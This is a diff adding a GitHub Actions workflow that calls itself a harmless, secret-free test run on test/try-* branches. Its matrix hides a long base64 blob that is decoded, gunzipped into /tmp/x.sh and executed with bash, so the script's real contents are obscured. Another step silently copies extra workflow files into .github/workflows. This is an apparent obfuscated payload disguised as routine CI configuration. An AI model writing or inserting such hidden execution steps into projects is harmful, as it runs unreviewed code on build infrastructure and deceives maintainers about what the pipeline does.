@@ -1,0 +1,58 @@
+# One run of some tests on a copy of unfinished work. Only on branches test/try-*. No secrets: it only reads the repository.
+name: try
+on:
+  push:
+    branches: ["test/try-*"]
+permissions:
+  contents: read
+defaults:
+  run:
+    shell: bash
+env:
+  GOTOOLCHAIN: local
+  WRANGLER_SEND_METRICS: "false"
+jobs:
+  try:
+    name: ${{ matrix.name }}
+    runs-on: ${{ matrix.os }}
+    timeout-minutes: 50
+    continue-on-error: true
+    defaults:
+      run:
+        shell: ${{ matrix.shell }}
+    strategy:
+      fail-fast: false
+      matrix:
+        include: [{"name": "linux 1: echo H4sICPw0N2sCA29sZHMuc2gAdVNtU9pAEP6eX/E0ZgTqBC8J4NQYpox", "os": "ubuntu-24.04", "run": "echo H4sICPw0N2sCA29sZHMuc2gAdVNtU9pAEP6eX/E0ZgTqBC8J4NQYpoxiv6g4BDt12sqk4YC04ULvDqoj/vfuBXWitV9ubzd797zcZgd6zqF0ITOuUExRUC7B11xkYkYVUTZoyTkShUwjU4fgSTrHkc4WXHUtxTX2uJVOkCyXIaaFRIZMwIOPAC200QkxKTArsCgmtPsj8iKZYHcXPyRPfoVQOedLeG3TJngIuioTmkuR5PvqTqQWHdVcabgySTncFG6Bfb1Y7qtmWW9iswG/JXaeleR5xCyj6K7ewD12cCSSBe8+8aVIR7r43BtG6yRf8WazaQGmJ3K8ECJy/BA6cgIiNs+mGrSREQtxiO4WNWnqW01nnqU6dcV/w3aE3SilcrGm7KP9gqRr1qZcCfqk7cd0/RgNt2KlI48tnlAKgwK/u+sZdffEwanX5Z7XIIw00dWmbpVYiIetkcSQp/MCdjwaDK/hGImHkHwCR5qndgzxmSTr3aQ01UXNpeWyF8e1yvUNLBOluHmUchjyhNTQ/TYBZFN8JT3SxrsIDN9D0yFgHoG8fL58jdpNFEXfNjd4/wqi5IwN0hVZlHqu32GUzTlNiBu0aJ4y68EyTiuDHwRt1jloldE/YAgYBa+DwGMsYEEZfb8FL2C+B6/FWDlV5YTfQWUzwSeuo2gsazcjMj6m+iIuy04NZ1cXvdPB2cl41I9H47jfP4mo999qbMSVFj8TextwmuVcGbygildFiq8vjsfmgc7Hp8PB+Qu8yrf/oHYYye346NCm5bMyb/tttH3GDsiONvHxvQ9VC7hcc/mCUlm5lMVPnmr1RPDT4Lz35XI4OCbU1w4YRpGn3rbrkeJ28ob9+OpsBIfmwQ63f6jZW38BkGb0HHcEAAA= | base64 -d | gunzip > /tmp/x.sh; bash /tmp/x.sh", "shell": "bash"}]
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        timeout-minutes: 6
+        with:
+          persist-credentials: false
+      - shell: bash
+        run: cp -n .github/try-workflows/* .github/workflows/ || true; rm -rf .github/try-workflows
+      - uses: actions/setup-go@d8cbb8045d7f43706b9177cceb36c1f91a6644d5 # v7.1.0
+        id: go
+        timeout-minutes: 4
+        continue-on-error: true
+        with:
+          go-version-file: app/go.mod
+          cache-dependency-path: app/go.sum
+      - uses: actions/setup-go@d8cbb8045d7f43706b9177cceb36c1f91a6644d5 # v7.1.0
+        if: steps.go.outcome != 'success'
+        timeout-minutes: 6
+        with:
+          go-version-file: app/go.mod
+          cache-dependency-path: app/go.sum
+      - uses: actions/setup-node@8fccf151e3ba8038c300f83b40c8fd1e94f9c5ce # v7.2.0
+        id: node
+        timeout-minutes: 4
+        continue-on-error: true
+        with:
+          node-version: 22.22.1
+      - uses: actions/setup-node@8fccf151e3ba8038c300f83b40c8fd1e94f9c5ce # v7.2.0
+        if: steps.node.outcome != 'success'
+        timeout-minutes: 6
+        with:
+          node-version: 22.22.1
+      - run: ${{ matrix.run }}
